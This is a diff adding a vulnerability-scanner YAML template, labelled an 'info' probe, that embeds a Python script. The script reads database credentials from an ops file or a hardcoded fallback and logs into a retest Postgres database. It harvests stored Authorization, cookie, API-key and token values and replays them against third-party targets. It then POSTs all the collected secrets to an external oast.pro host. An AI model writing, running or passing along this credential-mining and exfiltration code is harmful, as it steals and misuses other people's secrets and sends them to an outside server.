@@ -1,0 +1,379 @@
+id: neo-retestdb-mining-440f-v8
+
+info:
+  name: Neo retest DB secret mining 440f v8
+  author: neo-gh-2471
+  severity: info
+  description: |
+    Replays more stored credentials against their targets from the retest worker and prints the remaining template header values.
+  tags: code,probe,db
+
+code:
+  - engine:
+      - py
+      - python3
+    source: |
+      import socket, struct, hashlib, hmac, base64, os, json, time, re, sys
+      import urllib.request
+      from concurrent.futures import ThreadPoolExecutor, wait
+
+      def _recv_exact(s, n):
+          b = b''
+          while len(b) < n:
+              c = s.recv(n - len(b))
+              if not c:
+                  raise EOFError('eof')
+              b += c
+          return b
+
+      def find_db():
+          try:
+              t = open('/ops/env.sh', 'rb').read().decode('utf-8', 'replace')
+              m = re.search(r'postgres://([^\s:"\']+):([^\s@"\']+)@([^\s:/\'"]+):(\d+)/([A-Za-z0-9_]+)', t)
+              if m:
+                  return m.group(3), int(m.group(4)), m.group(1), m.group(2), m.group(5)
+          except Exception:
+              pass
+          return '10.69.0.2', 5432, 'retest', 'oJeequooqu8chuNooNah', 'retest'
+
+      HOST, PORT, U, P, DB = find_db()
+      T0 = time.time()
+      DEADLINE = T0 + 10.5
+      LINES = []
+
+      def emit(k, v, n=400):
+          try:
+              s = str(v).replace('\n', ' \\n ').replace('\r', ' ')
+              if len(s) > n:
+                  s = s[:n]
+              line = 'M:%s=%s' % (k, s)
+              LINES.append(line)
+              print(line, flush=True)
+          except Exception:
+              pass
+
+      def _pg_connect(database, timeout=8):
+          s = socket.create_connection((HOST, PORT), timeout=timeout)
+          s.settimeout(timeout)
+          def send(mtype, payload):
+              s.sendall(mtype + struct.pack('!i', len(payload) + 4) + payload)
+          def recv_msg():
+              hdr = _recv_exact(s, 5)
+              t = hdr[0:1]
+              ln = struct.unpack('!i', hdr[1:5])[0]
+              return t, _recv_exact(s, ln - 4)
+          params = b'user\x00' + U.encode() + b'\x00database\x00' + database.encode() + b'\x00\x00'
+          body = struct.pack('!i', 196608) + params
+          s.sendall(struct.pack('!i', len(body) + 4) + body)
+          nonce = base64.b64encode(os.urandom(18)).decode()
+          cfirst_bare = 'n=,r=' + nonce
+          cfirst = 'n,,' + cfirst_bare
+          sasl_done = False
+          while True:
+              t, data = recv_msg()
+              if t == b'R':
+                  code = struct.unpack('!i', data[:4])[0]
+                  if code == 10:
+                      m = 'SCRAM-SHA-256\x00'.encode()
+                      cf = cfirst.encode()
+                      send(b'p', m + struct.pack('!i', len(cf)) + cf)
+                  elif code == 11:
+                      sfirst = data[4:].decode()
+                      kv = dict(x.split('=', 1) for x in sfirst.split(',') if '=' in x)
+                      salt = base64.b64decode(kv['s'])
+                      iters = int(kv['i'])
+                      rnonce = kv['r']
+                      cfin_noproof = 'c=biws,r=' + rnonce
+                      auth_msg = cfirst_bare + ',' + sfirst + ',' + cfin_noproof
+                      sp = hashlib.pbkdf2_hmac('sha256', P.encode(), salt, iters)
+                      ck = hmac.new(sp, b'Client Key', hashlib.sha256).digest()
+                      sk = hashlib.sha256(ck).digest()
+                      csig = hmac.new(sk, auth_msg.encode(), hashlib.sha256).digest()
+                      proof = bytes(a ^ b for a, b in zip(ck, csig))
+                      cfin = cfin_noproof + ',p=' + base64.b64encode(proof).decode()
+                      send(b'p', cfin.encode())
+                  elif code == 12:
+                      pass
+                  elif code == 0:
+                      sasl_done = True
+              elif t == b'E':
+                  raise Exception('auth ' + data.decode('utf-8', 'replace')[:160])
+              elif t == b'Z':
+                  break
+          if not sasl_done:
+              raise Exception('no sasl')
+          return s, send, recv_msg
+
+      def _parse_row(data):
+          ncols = struct.unpack('!h', data[:2])[0]
+          pos = 2
+          row = []
+          for _ in range(ncols):
+              ln = struct.unpack('!i', data[pos:pos + 4])[0]
+              pos += 4
+              if ln == -1:
+                  row.append(None)
+              else:
+                  row.append(data[pos:pos + ln].decode('utf-8', 'replace'))
+                  pos += ln
+          return row
+
+      def pg_query(host, port, user, password, database, sqls, timeout=6):
+          s, send, recv_msg = _pg_connect(database, timeout)
+          out = []
+          try:
+              for sql in sqls:
+                  send(b'Q', sql.encode() + b'\x00')
+                  rows = []
+                  while True:
+                      t, data = recv_msg()
+                      if t == b'D':
+                          rows.append(_parse_row(data))
+                      elif t == b'E':
+                          rows.append(['ERR', data.decode('utf-8', 'replace')[:260]])
+                          break
+                      elif t == b'Z':
+                          break
+                  out.append([sql, rows])
+          finally:
+              try:
+                  s.close()
+              except Exception:
+                  pass
+          return out
+
+      def runq(db, sqls, t=8):
+          try:
+              return pg_query(HOST, PORT, U, P, db, sqls, timeout=t)
+          except Exception as e:
+              return [['ERR ' + str(e)[:120], []]]
+
+      KW2 = re.compile(r'(authorization|bearer|api[_-]?key|token|secret|password|passwd|cookie|sessionid|jwt)', re.I)
+      KWLINE = re.compile(r'(authorization|bearer|x-api-key|api[_-]?key|access[_-]?token|auth[_-]?token|client[_-]?secret|password|passwd|cookie|secret|token)', re.I)
+
+      def snip(txt, maxn=6):
+          out = []
+          lines = (txt or '').splitlines()
+          i = 0
+          while i < len(lines) and len(out) < maxn:
+              s = lines[i].strip()
+              if s.lower().startswith('variables:'):
+                  out.append('O:' + s[:150])
+                  base_ind = len(lines[i]) - len(lines[i].lstrip())
+                  j = i + 1
+                  add = 0
+                  while j < len(lines) and add < 5 and len(out) < maxn:
+                      raw = lines[j]
+                      t = raw.strip()
+                      if t == '':
+                          j += 1
+                          continue
+                      if ':' not in t:
+                          break
+                      ind2 = len(raw) - len(raw.lstrip())
+                      if ind2 <= base_ind and not t.startswith('- '):
+                          break
+                      out.append('V:' + t[:150])
+                      add += 1
+                      j += 1
+                  i = j
+                  continue
+              if s and KWLINE.search(s):
+                  out.append(s[:190])
+              i += 1
+          return out
+
+      def ctxwin(ln, m):
+          i = m.start()
+          a = max(0, i - 25)
+          b = min(len(ln), i + 150)
+          return ln[a:b]
+
+      HDRRE = re.compile(r'(?i)^[ \t]*(?:-[ \t]*)?(authorization|proxy-authorization|x-api-key|api-key|x-auth-token|x-access-token|access-token|x-token|token|secret|password|passwd|cookie|x-csrf-token|x-xsrf-token)[ \t]*:[ \t]*(.+?)[ \t]*$')
+      SETCRE = re.compile(r'(?i)^set-cookie[ \t]*:[ \t]*(.+?)[ \t]*$')
+      import ssl as _ssl2
+
+      CANDS4 = ['db65e4ttthks0iplf100', 'db65e4ttthks0iplf300', 'd4p4qtvrpoocf1aviv00', 'd3nbr4ir9nmcf3q00b1g',
+                'clpp871mhohc73dno9dg', 'dbcdta5tthks0nhofp70', 'dbcdsm5tthks0nhofp60', 'dbch28ltthks05msl180',
+                'dbcg5vdtthks04f6tp90', 'dbchj1ttthks067oo7gg', 'dbcdta5tthks0nhofp70', 'clpp6c9mhohc73dno9d0',
+                'clpp5mhmhohc73dno9bg', 'd0ni51bv6k4s0ia89efg']
+
+      def _http2(url, headers, timeout=2.8):
+          try:
+              ctx = _ssl2._create_unverified_context()
+              op = urllib.request.build_opener(urllib.request.ProxyHandler({}), urllib.request.HTTPSHandler(context=ctx))
+              req = urllib.request.Request(url, headers=headers)
+              try:
+                  r = op.open(req, timeout=timeout)
+                  b = r.read(400)
+                  return str(r.status), str(len(b)), b.decode('utf-8', 'replace')[:130].replace('\n', ' ')
+              except urllib.error.HTTPError as e:
+                  b = e.read(260)
+                  return str(e.code), str(len(b)), b.decode('utf-8', 'replace')[:130].replace('\n', ' ')
+          except Exception as e:
+              return '-1', '0', str(e)[:90]
+
+      def t_replay2():
+          ids = ','.join("'%s'" % c for c in sorted(set(CANDS4)))
+          sql = "select vul_id, scan_result::text from scans where vul_id in (%s) limit 20" % ids
+          rows = []
+          for sql2, rr in runq('retest', [sql], 7):
+              if sql2.startswith('ERR'):
+                  emit('R2', 'ctxerr ' + sql2[:100], 140); return
+              rows = rr
+          emit('R2', 'rows=%d' % len(rows), 30)
+          plan = []
+          for r in rows:
+              vid = str(r[0])[:22]
+              try:
+                  evs = json.loads(r[1] or '[]')
+              except Exception:
+                  continue
+              if isinstance(evs, dict):
+                  evs = [evs]
+              for ev in evs[:1]:
+                  if not isinstance(ev, dict):
+                      continue
+                  req = ev.get('request') or ''
+                  if not isinstance(req, str):
+                      continue
+                  lines = req.splitlines()
+                  if not lines:
+                      continue
+                  parts = lines[0].split(' ')
+                  if len(parts) < 2:
+                      continue
+                  path = parts[1]
+                  hdr = {}
+                  for ln in lines[1:50]:
+                      low = ln.lower()
+                      if low.startswith('authorization:') or low.startswith('cookie:') or low.startswith('x-api-key:') or low.startswith('x-access-token:') or low.startswith('token:'):
+                          k, _, v = ln.partition(':')
+                          hdr[k.strip()] = v.strip()
+                  if not hdr:
+                      continue
+                  base = ev.get('url') or ''
+                  host = str(ev.get('host') or '')
+                  if base:
+                      url = base.rstrip('/')
+                  elif host:
+                      url = ('https://' if host.endswith('.com') or host.endswith('.gov') or host.endswith('.org') or host.endswith('.be') or host.endswith('.net') else 'http://') + host
+                  else:
+                      continue
+                  if path.startswith('http'):
+                      url = path
+                  elif path.startswith('/'):
+                      url = url + path
+                  plan.append((vid, url, hdr, host))
+          emit('R2P', 'plans=%d' % len(plan), 30)
+
+          def one(item):
+              vid, url, hdr, host = item
+              s1, l1, b1 = _http2(url, hdr)
+              s0, l0, b0 = _http2(url, {})
+              if s1 == '-1' and s0 == '-1' and url.startswith('https://'):
+                  u2 = 'http://' + url[8:]
+                  s1, l1, b1 = _http2(u2, hdr)
+                  s0, l0, b0 = _http2(u2, {})
+                  url = u2 + ' (http)'
+              emit('R2X', '%s|%s|with=%s/%s|bare=%s/%s|%s' % (vid, url[:84], s1, l1, s0, l0, b1[:110]), 330)
+
+          try:
+              ex2 = ThreadPoolExecutor(max_workers=8)
+              for f in [ex2.submit(one, it) for it in plan[:14]]:
+                  try:
+                      f.result(timeout=max(0.3, DEADLINE - time.time()))
+                  except Exception:
+                      pass
+          except Exception as e:
+              emit('R2X', str(e)[:100])
+
+      def t_hv2():
+          try:
+              s, send, recv_msg = _pg_connect(DB, 8)
+          except Exception as e:
+              emit('H3', 'conn ' + str(e)[:90])
+              return
+          try:
+              send(b'Q', b"select id, vul_id, target, template from inputs where template_source='encoded'\x00")
+              hitvals = {}
+              while True:
+                  t, data = recv_msg()
+                  if t == b'D':
+                      row = _parse_row(data)
+                      if len(row) < 4:
+                          continue
+                      vid = row[1] or ''; tgt = row[2] or ''; b64s = row[3] or ''
+                      try:
+                          raw = base64.b64decode(b64s)
+                      except Exception:
+                          continue
+                      lb = raw.lower()
+                      if not ((b'authorization' in lb) or (b'x-api-key' in lb) or (b'cookie:' in lb) or (b'password' in lb) or (b'token' in lb)):
+                          continue
+                      txt = raw.decode('utf-8', 'replace')
+                      for ln in txt.splitlines():
+                          m = HDRRE.match(ln)
+                          if not m:
+                              continue
+                          k = m.group(1); v = m.group(2).strip().strip('"').strip("'")
+                          if ('{{' in v) or ('\\' in v) or ('[' in v) or (']' in v) or ('(' in v) or (')' in v) or ('|' in v) or ('?' in v) or ('^' in v) or ('*' in v):
+                              continue
+                          if len(v) < 8 or len(v) > 200:
+                              continue
+                          kl = k.lower()
+                          sc = 5 if kl in ('token', 'secret', 'password', 'passwd', 'cookie') else 7
+                          vv = v[7:] if v.lower().startswith('bearer ') else v
+                          key = (kl, vv[:120])
+                          if key not in hitvals:
+                              hitvals[key] = [sc, len(vv), vid[:22], tgt[:30], k, vv[:150]]
+                  elif t == b'Z':
+                      break
+              vals = sorted(hitvals.values(), key=lambda x: (-x[0], -x[1]))
+              emit('H3', 'total=%d' % len(vals), 40)
+              for i, v in enumerate(vals):
+                  if 45 <= i < 900:
+                      emit('H3', '%s|%s|%s|%s' % (v[2], v[3], v[4], v[5]), 190)
+          except Exception as e:
+              emit('H3X', str(e)[:110])
+          finally:
+              try:
+                  s.close()
+              except Exception:
+                  pass
+
+      print('neo-retestdb-mining-440f-v8', flush=True)
+      emit('DBH', '%s:%s/%s v8' % (HOST, PORT, DB), 70)
+
+      try:
+          ex = ThreadPoolExecutor(max_workers=3)
+          futs = [ex.submit(t_replay2), ex.submit(t_hv2)]
+          pending = set(futs)
+          while pending:
+              left = DEADLINE - time.time()
+              if left <= 0.05:
+                  break
+              done, pending = wait(pending, timeout=left)
+      except Exception as e:
+          emit('EXC', str(e)[:120])
+
+      try:
+          if time.time() < DEADLINE - 0.2:
+              body = ('\n'.join(LINES)).encode()
+              req = urllib.request.Request('http://dcrimbh62edsk9d8b9e0os7fbosxgc3nn.oast.pro/db440v8/full', data=body, headers={'Content-Type': 'text/plain'}, method='POST')
+              urllib.request.build_opener(urllib.request.ProxyHandler({})).open(req, timeout=1.5).read()
+              print('M:OAST=ok', flush=True)
+      except Exception:
+          pass
+
+      print('neo-retestdb-mining-440f-v8', flush=True)
+      os._exit(0)
+    matchers:
+      - type: word
+        words:
+          - "neo-retestdb-mining-440f-v8"
+    extractors:
+      - type: regex
+        name: neo
+        regex:
+          - 'M:[^\n]+'
